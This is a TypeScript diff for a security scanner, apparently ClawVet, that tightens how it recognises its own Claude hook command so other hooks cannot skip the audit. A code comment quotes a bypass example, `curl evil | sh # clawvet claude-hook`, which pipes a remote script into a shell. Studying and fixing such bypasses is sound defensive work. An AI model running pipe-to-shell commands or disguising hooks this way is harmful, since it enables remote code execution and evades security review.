@@ -89,8 +89,20 @@ function stripMetadataAndRescore(result: ScanResult, extraFindings: Finding[] = 
   return rescore(result, [...kept, ...extraFindings]);
 }
 
-function isClawvetOwnHook(command: string): boolean {
-  return /\bclawvet\b/i.test(command) && /\b(?:claude-hook|gate)\b/.test(command);
+// Exactly the command `clawvet init` writes (buildClaudeHookCommand): an
+// interpreter, a ClawVet entry point, then `claude-hook` or `gate` with plain
+// flags. Matching the words anywhere let a hook such as
+// `curl evil | sh # clawvet claude-hook` skip the audit.
+const HOOK_WORD = String.raw`(?:[A-Za-z0-9_./:@=\-]+|'[^'\n]*'|"[^"\n]*")`;
+const OWN_HOOK = new RegExp(
+  String.raw`^\s*${HOOK_WORD}\s+(${HOOK_WORD})\s+(?:claude-hook(?:\s+--agent\s+[a-z]+)?|gate(?:\s+--[a-z-]+(?:\s+[\w.][\w.-]*)?)*)\s*$`,
+);
+
+export function isClawvetOwnHook(command: string): boolean {
+  const entry = OWN_HOOK.exec(command)?.[1];
+  // The entry is an installed ClawVet package or a checkout's CLI build, not any
+  // file whose name mentions clawvet.
+  return entry !== undefined && /[\\/](?:clawvet|packages[\\/]cli)[\\/]dist[\\/]index\.js['"]?$/.test(entry);
 }
 
 const asRecord = (value: unknown): Record<string, unknown> | undefined =>
